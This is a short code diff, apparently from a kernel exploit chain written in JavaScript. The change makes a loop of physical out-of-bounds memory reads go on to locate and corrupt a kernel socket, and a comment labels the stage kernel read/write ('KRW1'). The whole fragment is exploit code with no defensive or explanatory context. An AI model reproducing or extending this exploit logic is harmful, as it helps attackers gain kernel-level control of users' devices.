@@ -1422,8 +1422,10 @@
           kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
           uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n)); // "KRW1+offset"
           if (kr == KERN_SUCCESS) {
-            success = true;
-            break;
+            if (find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false) == KERN_SUCCESS) {
+              success = true;
+              break;
+            }
           }
           seeking_offset += PAGE_SIZE;
         }
